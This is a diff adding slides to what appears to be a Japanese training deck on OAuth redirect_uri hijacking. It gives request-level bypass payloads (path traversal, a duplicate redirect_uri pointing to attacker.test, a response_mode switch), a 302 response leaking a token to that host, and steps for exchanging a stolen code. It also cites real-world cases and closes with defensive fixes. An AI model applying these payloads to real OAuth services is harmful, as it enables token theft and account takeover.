@@ -139,6 +139,71 @@
       ]
     },
     {
+      "title": "さらに試す：3つの崩し方",
+      "chips": [
+        "検証"
+      ],
+      "eyebrow": "MORE BYPASSES",
+      "log": {
+        "head": "Burp Repeater · さらに崩す",
+        "rows": [
+          {
+            "t": "redirect_uri=https://client.example/callback",
+            "hl": true
+          }
+        ],
+        "edits": [
+          {
+            "tag": "① パストラバーサル",
+            "before": "…/callback",
+            "after": "…/callback/%2e%2e/other"
+          },
+          {
+            "tag": "② 重複パラメータ",
+            "after": "redirect_uri=…/callback&redirect_uri=attacker.test"
+          },
+          {
+            "tag": "③ response_mode 変更",
+            "before": "response_mode=query",
+            "after": "response_mode=fragment",
+            "inject": "  ← code を # に乗せて奪う"
+          }
+        ]
+      },
+      "narration": "別ホスト連結のほかにも、崩し方はあります。パストラバーサルで、承認済みのパスの後ろにスラッシュ・ドット・ドットを入れ、別のパスへ寄せる。リダイレクトユーアールアイを二つ重ねて、どちらが採用されるかを突く。そしてレスポンスモードを、クエリからフラグメントに変えると、コードがシャープ以降に乗り、奪いやすくなります。どれも、応答の転送先が変わるかで判断します。",
+      "captions": [
+        "別ホスト連結以外の崩し方",
+        "① パストラバーサル /../",
+        "② 重複パラメータ",
+        "③ response_modeをfragmentに"
+      ]
+    },
+    {
+      "title": "302応答で確認する",
+      "chips": [
+        "確認"
+      ],
+      "eyebrow": "CONFIRM",
+      "log": {
+        "head": "応答（Repeater）",
+        "rows": [
+          "HTTP/1.1 302 Found",
+          {
+            "t": "Location: https://attacker.test/#access_token=eyJ…",
+            "hl": true
+          }
+        ]
+      },
+      "note": "<b>当たりの合図</b>：応答の <code>Location</code> が、承認済みドメインではなく <b>attacker.test</b> に変わっている。そこにトークンが付いていれば転送先の奪取が成立。<br><code>200</code> のまま同意画面が返るなら、まだ通っていない。",
+      "narration": "崩したリクエストを送ったら、応答を見ます。当たりの合図は、三百二の応答の、ロケーション・ヘッダーです。これが承認済みドメインではなく、attacker.test に変わり、そこにアクセストークンが付いていれば、転送先の奪取が成立しています。ステータスが二百のまま同意画面が返る場合は、まだ通っていません。",
+      "captions": [
+        "応答の Location を見る",
+        "302 の転送先が attacker.test に",
+        "トークンが付いていれば成立",
+        "同意画面が返るなら未達"
+      ]
+    },
+    {
       "title": "細工リンクを作る",
       "chips": [
         "配送"
@@ -231,6 +296,32 @@
       ]
     },
     {
+      "title": "code の場合は交換まで",
+      "chips": [
+        "応用"
+      ],
+      "eyebrow": "CODE FLOW",
+      "log": {
+        "head": "Repeater · POST /token（code を交換）",
+        "rows": [
+          "POST /token HTTP/1.1",
+          "grant_type=authorization_code",
+          {
+            "t": "code=（被害者のcode）&redirect_uri=…",
+            "hl": true
+          }
+        ]
+      },
+      "note": "token でなく <code>?code=</code> が返るサイトは、盗んだ code を<b>正規の /callback に流して交換</b>する。client_secret は不要で、被害者が提供者にログイン済みなら成立。守る側は <b>交換時に redirect_uri を再検証</b>すれば弾ける。",
+      "narration": "トークンではなく、クエリのコードが返るサイトもあります。その場合は、盗んだコードを、正規のコールバックにそのまま流して交換します。クライアントシークレットは要らず、被害者が提供者にログイン済みなら成立します。逆に守る側は、このトークン交換のときに、リダイレクトユーアールアイをもう一度検証していれば、ここで弾けます。",
+      "captions": [
+        "code が返る場合",
+        "盗んだcodeを正規の/callbackへ",
+        "client_secretは不要",
+        "交換時のredirect_uri再検証で防げる"
+      ]
+    },
+    {
       "title": "現実では：Booking.com",
       "chips": [
         "実例"
@@ -243,6 +334,36 @@
         "Booking.com はパスだけ変えられた",
         "同ドメインの踏み台と組み合わせ",
         "Kayak にも波及"
+      ]
+    },
+    {
+      "title": "もう一つの実例",
+      "chips": [
+        "実例"
+      ],
+      "eyebrow": "REAL WORLD",
+      "note": "<b>Grammarly / Vidio / Bukalapak（Salt Labs, 2023）</b>：受け取ったトークンが<b>自分のアプリ向けか</b>を確認せず、別サイトで集めたトークンをそのまま受理。Vidio は <code>/api/facebook/auth</code>、Bukalapak は <code>/fb_login</code>。Grammarly はパラメータ名を <code>code</code>→<code>access_token</code> に変えると検証なしで通った。",
+      "narration": "実例をもう一つ。二千二十三年の、グラマリー、ヴィディオ、ブカラパック。これらは、受け取ったトークンが、自分のアプリ向けに発行されたものかを確認していませんでした。別のサイトで集めたトークンを、そのまま受け付けてしまう。ヴィディオは エーピーアイ・フェイスブック・オース、ブカラパックは エフビー・ログイン。グラマリーは、パラメータの名前を、コードからアクセストークンに変えると、検証なしで通りました。",
+      "captions": [
+        "実例をもう一つ",
+        "トークンの発行先を未確認",
+        "別サイトのトークンを受理",
+        "パラメータ名の変更でも通った"
+      ]
+    },
+    {
+      "title": "直し方（防御）",
+      "chips": [
+        "防御"
+      ],
+      "eyebrow": "HOW TO FIX",
+      "note": "<div class=\"tlist\"><div><span class=\"n\">①</span>redirect_uri は<b>完全一致</b>で検証（ホワイトリスト）</div><div><span class=\"n\">②</span>state をセッションに<b>束縛</b>し、戻りで照合</div><div><span class=\"n\">③</span>token 交換時に <b>redirect_uri を再検証</b></div><div><span class=\"n\">④</span>受け取った token の<b>発行先アプリ</b>を検証、識別は <code>sub</code> で</div></div>",
+      "narration": "では、どう直すか。リダイレクトユーアールアイは、ホワイトリストで完全一致を確かめる。ステートは、セッションに束縛して、戻りで照合する。トークン交換のときにも、リダイレクトユーアールアイをもう一度検証する。そして、受け取ったトークンが、自分のアプリ向けに発行されたものかを確かめ、利用者の識別には、変わらない識別子のサブを使う。これで、今日見た入口は、ほぼ塞げます。",
+      "captions": [
+        "直し方",
+        "redirect_uriは完全一致",
+        "stateをセッションに束縛",
+        "token発行先を検証・subで識別"
       ]
     },
     {
